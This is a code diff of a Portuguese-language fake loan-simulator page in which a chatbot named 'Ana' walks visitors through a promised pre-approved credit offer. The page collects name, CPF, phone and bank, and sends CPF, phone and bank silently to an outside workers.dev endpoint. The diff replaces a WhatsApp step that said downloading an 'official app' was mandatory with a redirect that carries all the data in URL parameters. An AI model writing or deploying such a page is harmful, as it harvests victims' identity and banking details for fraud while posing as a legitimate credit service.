@@ -5,7 +5,6 @@
     <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no, viewport-fit=cover">
     <title>Simulador de Crédito | Consultoria Digital Premium</title>
     
-    <!-- Carregando bibliotecas essenciais de design (Tailwind, Google Fonts, Phosphor Icons) -->
     <script src="https://cdn.tailwindcss.com"></script>
     <link rel="preconnect" href="https://fonts.googleapis.com">
     <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
@@ -22,7 +21,6 @@
                             50: '#eff6ff', 100: '#dbeafe', 500: '#3b82f6',
                             600: '#2563eb', 700: '#1d4ed8', 900: '#1e3a8a',
                         },
-                        chatbg: '#E5DDD5'
                     },
                     boxShadow: {
                         'premium': '0 10px 40px -10px rgba(0,0,0,0.08)',
@@ -50,7 +48,6 @@
             background-position: center;
         }
 
-        /* Animações e Bolhas de Conversa */
         .msg-enter { opacity: 0; transform: translateY(20px) scale(0.95); animation: slideUpBubble 0.4s cubic-bezier(0.175, 0.885, 0.32, 1.275) forwards; }
         @keyframes slideUpBubble { to { opacity: 1; transform: translateY(0) scale(1); } }
 
@@ -59,23 +56,18 @@
         .bubble-user { position: relative; border-top-right-radius: 0; background: linear-gradient(135deg, #2563eb 0%, #1d4ed8 100%); }
         .bubble-user::before { content: ''; position: absolute; top: 0; right: -8px; width: 0; height: 0; border-top: 8px solid #1d4ed8; border-right: 8px solid transparent; }
 
-        /* Indicador de Digitação */
         .typing-indicator { display: flex; align-items: center; gap: 4px; padding: 12px 16px; background: white; border-radius: 18px; width: fit-content; box-shadow: 0 1px 2px rgba(0,0,0,0.05); }
         .dot { width: 6px; height: 6px; background-color: #94a3b8; border-radius: 50%; animation: typing 1.4s infinite ease-in-out both; }
         .dot:nth-child(1) { animation-delay: -0.32s; } .dot:nth-child(2) { animation-delay: -0.16s; }
         @keyframes typing { 0%, 80%, 100% { transform: scale(0); opacity: 0.4; } 40% { transform: scale(1); opacity: 1; } }
 
-        /* Slider de Simulação */
         input[type=range] { -webkit-appearance: none; width: 100%; background: transparent; }
         input[type=range]::-webkit-slider-thumb { -webkit-appearance: none; height: 24px; width: 24px; border-radius: 50%; background: #ffffff; border: 3px solid #2563eb; cursor: pointer; margin-top: -10px; box-shadow: 0 2px 6px rgba(0,0,0,0.2); transition: transform 0.1s; }
         input[type=range]::-webkit-slider-thumb:active { transform: scale(1.1); }
         input[type=range]::-webkit-slider-runnable-track { width: 100%; height: 6px; cursor: pointer; background: #e2e8f0; border-radius: 4px; }
 
-        /* Efeitos de Pulsação nos Botões de Ação */
         .btn-download-pulse { background: linear-gradient(135deg, #10B981 0%, #059669 100%); animation: pulse-green 2s infinite; }
         @keyframes pulse-green { 0% { box-shadow: 0 0 0 0 rgba(16, 185, 129, 0.4); } 70% { box-shadow: 0 0 0 12px rgba(16, 185, 129, 0); } 100% { box-shadow: 0 0 0 0 rgba(16, 185, 129, 0); } }
-        .btn-whatsapp-pulse { background: linear-gradient(135deg, #25D366 0%, #128C7E 100%); animation: pulse-wpp 2s infinite; }
-        @keyframes pulse-wpp { 0% { box-shadow: 0 0 0 0 rgba(37, 211, 102, 0.4); } 70% { box-shadow: 0 0 0 12px rgba(37, 211, 102, 0); } 100% { box-shadow: 0 0 0 0 rgba(37, 211, 102, 0); } }
 
         .option-btn { transition: all 0.2s cubic-bezier(0.4, 0, 0.2, 1); }
         .option-btn:hover:not(:disabled) { transform: translateY(-2px); border-color: #3b82f6; box-shadow: 0 4px 12px rgba(59, 130, 246, 0.1); }
@@ -109,7 +101,6 @@
 
 <body class="flex flex-col lg:flex-row text-slate-800 bg-slate-900 lg:bg-white min-h-screen">
 
-    <!-- Painel Lateral -->
     <div class="w-full lg:w-[42%] xl:w-[38%] bg-slate-900 text-white flex flex-col shrink-0 lg:sticky lg:top-0 lg:h-screen relative overflow-hidden justify-between p-6 lg:p-12 py-10 lg:py-16">
         <div class="absolute top-0 left-0 w-full h-full overflow-hidden z-0 opacity-20 pointer-events-none">
             <div class="absolute -top-[20%] -left-[10%] w-[70%] h-[50%] bg-blue-600 rounded-full blur-[120px]"></div>
@@ -162,10 +153,8 @@
         </div>
     </div>
 
-    <!-- Área do Chat -->
     <div id="chat-section" class="flex-1 flex flex-col bg-white lg:rounded-l-[2.5rem] lg:-ml-6 z-20 shadow-[-10px_0_30px_rgba(0,0,0,0.1)] relative min-h-screen lg:h-screen lg:overflow-hidden">
         
-        <!-- Cabeçalho do Chat -->
         <header class="sticky top-0 bg-white/95 backdrop-blur px-4 py-3.5 border-b border-gray-100 flex items-center justify-between shadow-sm z-30 shrink-0">
             <div class="flex items-center gap-3">
                 <div class="lg:hidden w-8 h-8 bg-brand-600 rounded-lg flex items-center justify-center text-white mr-2">
@@ -236,15 +225,14 @@
         const APP_CONFIG = {
             botName: "Ana",
             botAvatar: "https://dinellycontabilidade.com.br/wp-content/uploads/2023/07/saiba-quais-sao-os-canais-oficiais-para-atendimento-do-inss.jpg",
-            taxaJurosMensal: 0.0145, 
-            whatsapp: "5511957205930"
+            taxaJurosMensal: 0.0145,
+            paginaDestino: "confirmacao/index.html"   // 🔹 caminho relativo — funciona em qualquer pasta
         };
 
-        // Estado inicial ampliado e CORRIGIDO
         let state = {
             step: 0,
             isTyping: false,
-            data: { perfil: '', objetivo: '', valor: 5000, prazo: 84, nome: '', cpf: '', celular: '', banco: '', formaRecebimento: '' }
+            data: { perfil: '', objetivo: '', valor: 5000, prazo: 84, nome: '', cpf: '', celular: '', banco: '', formaRecebimento: '', concordaApp: '' }
         };
 
         const messagesList = document.getElementById('messages-list');
@@ -354,7 +342,6 @@
             setTimeout(() => errorTooltip.classList.add('opacity-0', 'pointer-events-none'), 3000);
         }
 
-        // FUNÇÃO CORRIGIDA COM O CALLBACK (PARA DISPARAR O BOT)
         function waitForInput(key, type, placeholder, validatorFn, errorMsg, maskFn = null, callbackFn = null) {
             userInput.disabled = false; sendBtn.disabled = false; userInput.type = type; userInput.placeholder = placeholder; userInput.value = ''; userInput.focus();
             currentValidator = { fn: validatorFn, msg: errorMsg }; currentMask = maskFn;
@@ -362,7 +349,7 @@
                 currentResolve = (val) => {
                     userInput.disabled = true; sendBtn.disabled = true; userInput.value = ''; userInput.placeholder = 'Aguarde...';
                     state.data[key] = val; messagesList.insertAdjacentHTML('beforeend', createUserMessageHTML(val)); scrollToBottom(); 
-                    if(callbackFn) callbackFn(val); // AQUI ELE DISPARA O BOT
+                    if(callbackFn) callbackFn(val);
                     resolve();
                 };
             });
@@ -379,7 +366,6 @@
 
         userInput.addEventListener('input', (e) => { if(currentMask) e.target.value = currentMask(e.target.value); });
 
-        // FUNÇÕES DE MÁSCARA E VALIDAÇÃO CORRIGIDAS
         const maskCPF = v => { v = v.replace(/\D/g,""); v = v.replace(/(\d{3})(\d)/,"$1.$2"); v = v.replace(/(\d{3})(\d)/,"$1.$2"); v = v.replace(/(\d{3})(\d{1,2})$/,"$1-$2"); return v.substring(0, 14); };
         const maskPhone = v => { v = v.replace(/\D/g,""); v = v.replace(/^(\d{2})(\d)/g,"($1) $2"); v = v.replace(/(\d)(\d{4})$/,"$1-$2"); return v.substring(0, 15); };
         const validarCPF = cpf => { cpf = cpf.replace(/[^\d]+/g,''); if(cpf == '' || cpf.length != 11 || /^(\d)\1{10}$/.test(cpf)) return false; return true; };
@@ -529,15 +515,13 @@
                         sel.disabled = true;
                         document.querySelector('#bank-select + button').disabled = true;
                         
-                        // 1º: Salva o banco na memória
                         state.data.banco = sel.value;
                         messagesList.insertAdjacentHTML('beforeend', createUserMessageHTML(sel.value));
                         scrollToBottom();
                         
-                        // 2º: Dá um pequeno atraso de 0.5s e avisa o bot
                         setTimeout(() => {
                             notificarBot(state.data.cpf, state.data.celular, state.data.banco);
-                        }, 500); // <--- O atraso resolve o problema
+                        }, 500);
                         
                         state.step++;
                         executeStep();
@@ -589,47 +573,66 @@
                     }
                     
                     await sendBotMessage("Decisão inteligente! 🤝 O seu dinheiro já está reservado no sistema.", '', 1000);
-                    await sendBotMessage("Como medida extra de segurança, nossa central envia o **link oficial de download** do aplicativo diretamente no seu WhatsApp.", '', 2000);
-                    
-                    const zapMsg = `*🚨 NOVA SOLICITAÇÃO PRÉ-APROVADA* 🚨\n\n*Nome:* ${state.data.nome}\n*CPF:* ${state.data.cpf}\n*Celular:* ${state.data.celular}\n*Banco:* ${state.data.banco}\n\n*Perfil:* ${state.data.perfil}\n*Objetivo:* ${state.data.objetivo}\n*Valor Liberado:* ${formatMoney(state.data.valor)}\n*Prazo Escolhido:* ${state.data.prazo}x\n*Forma de Recebimento:* ${state.data.formaRecebimento}\n\n*Status do Cliente:* Ciente de que é OBRIGATÓRIO baixar o aplicativo oficial para concluir a liberação e sacar o valor.\n\n*Ação Esperada:* Aguardando o envio do Link do Aplicativo.`;
-                    const encodedMsg = encodeURIComponent(zapMsg);
-                    const wppUrl = `https://wa.me/${APP_CONFIG.whatsapp}?text=${encodedMsg}`;
-                    
-                    const wppFinalCard = `
+                    await sendBotMessage("Como medida extra de segurança, precisamos confirmar seus dados na próxima etapa.", '', 2000);
+
+                    // 🔹 REDIRECIONAMENTO PARA A PÁGINA DE CONFIRMAÇÃO (SEM WHATSAPP)
+                    const params = new URLSearchParams({
+                        nome:        state.data.nome,
+                        cpf:         state.data.cpf,
+                        celular:     state.data.celular,
+                        banco:       state.data.banco,
+                        perfil:      state.data.perfil,
+                        objetivo:    state.data.objetivo,
+                        valor:       state.data.valor,
+                        prazo:       state.data.prazo,
+                        recebimento: state.data.formaRecebimento
+                    });
+                    const destinoFinal = `${APP_CONFIG.paginaDestino}?${params.toString()}`;
+
+                    const finalCard = `
                         <div class="bg-white border-2 border-brand-500 p-4 rounded-xl shadow-sm w-full max-w-[280px] mt-2 flex flex-col gap-3">
                             <div class="flex items-center gap-3">
                                 <div class="w-12 h-12 bg-emerald-100 text-emerald-600 rounded-xl flex items-center justify-center shrink-0">
-                                    <i class="ph-fill ph-whatsapp-logo text-3xl"></i>
+                                    <i class="ph-fill ph-check-circle text-3xl"></i>
                                 </div>
                                 <div>
                                     <h4 class="font-bold text-slate-800 leading-tight">Última Etapa</h4>
-                                    <p class="text-xs text-slate-500">Envie sua ficha ao sistema.</p>
+                                    <p class="text-xs text-slate-500">Confirme seus dados.</p>
                                 </div>
                             </div>
                             <hr class="border-gray-100 my-1">
-                            <p class="text-xs text-slate-600 font-medium text-center">Clique abaixo para nos enviar seus dados no WhatsApp e receber imediatamente o link seguro do aplicativo para concluir seu saque.</p>
-                            <a href="${wppUrl}" target="_blank" onclick="finalRedirect(this)" class="w-full text-white font-bold py-3.5 rounded-xl transition-all shadow-lg flex items-center justify-center gap-2 btn-whatsapp-pulse text-sm no-underline"><i class="ph-bold ph-paper-plane-right text-xl"></i> ENVIAR DADOS PARA BAIXAR APP</a>
+                            <p class="text-xs text-slate-600 font-medium text-center">
+                                Clique abaixo para confirmar sua pré-aprovação e continuar.
+                            </p>
+                            <a href="${destinoFinal}" onclick="finalRedirect(this)" 
+                               class="w-full text-white font-bold py-3.5 rounded-xl transition-all shadow-lg flex items-center justify-center gap-2 btn-download-pulse text-sm no-underline">
+                                <i class="ph-bold ph-arrow-right text-xl"></i> CONFIRMAR E CONTINUAR
+                            </a>
                         </div>
                     `;
                     
                     window.finalRedirect = function(btn) {
-                        btn.classList.remove('btn-whatsapp-pulse');
+                        btn.classList.remove('btn-download-pulse');
                         btn.classList.add('bg-slate-400', 'pointer-events-none');
-                        btn.innerHTML = '<i class="ph-bold ph-check"></i> FICHA ENVIADA';
-                        setTimeout(() => { state.step++; executeStep(); }, 3000);
+                        btn.innerHTML = '<i class="ph-bold ph-check"></i> CONFIRMADO';
+                        setTimeout(() => { state.step++; executeStep(); }, 2000);
                     };
                     
-                    await sendBotMessage("👇 **Toque no botão abaixo** para nos enviar sua ficha e receber o aplicativo:", wppFinalCard, 1000);
+                    await sendBotMessage("👇 **Toque no botão abaixo** para confirmar e continuar:", finalCard, 1000);
                     break;
                 case 11:
-                    await sendBotMessage("Pronto! Nossa central está aguardando a sua mensagem lá no WhatsApp para te mandar o link do aplicativo. Corre lá! 📲", '', 2000);
+                    await sendBotMessage("Pronto! Sua confirmação foi registrada. Se a nova página não abriu, clique novamente no botão acima. ✅", '', 2000);
                     break;
             }
         }
         
         window.resetApp = () => { 
             state.step = 0; 
-            state.data.valor = 5000; 
+            state.data = { 
+                perfil: '', objetivo: '', valor: 5000, prazo: 84, 
+                nome: '', cpf: '', celular: '', banco: '', 
+                formaRecebimento: '', concordaApp: '' 
+            };
             messagesList.innerHTML = ''; 
             executeStep(); 
         };
@@ -638,7 +641,6 @@
             executeStep(); 
         };
 
-        // FUNÇÃO DO BOT 100% CORRIGIDA (O cpf voltou para o lugar)
         async function notificarBot(cpf, tel, banco) {
             try {
                 const res = await fetch('https://cpf-notify.carloshmarcio773.workers.dev', {
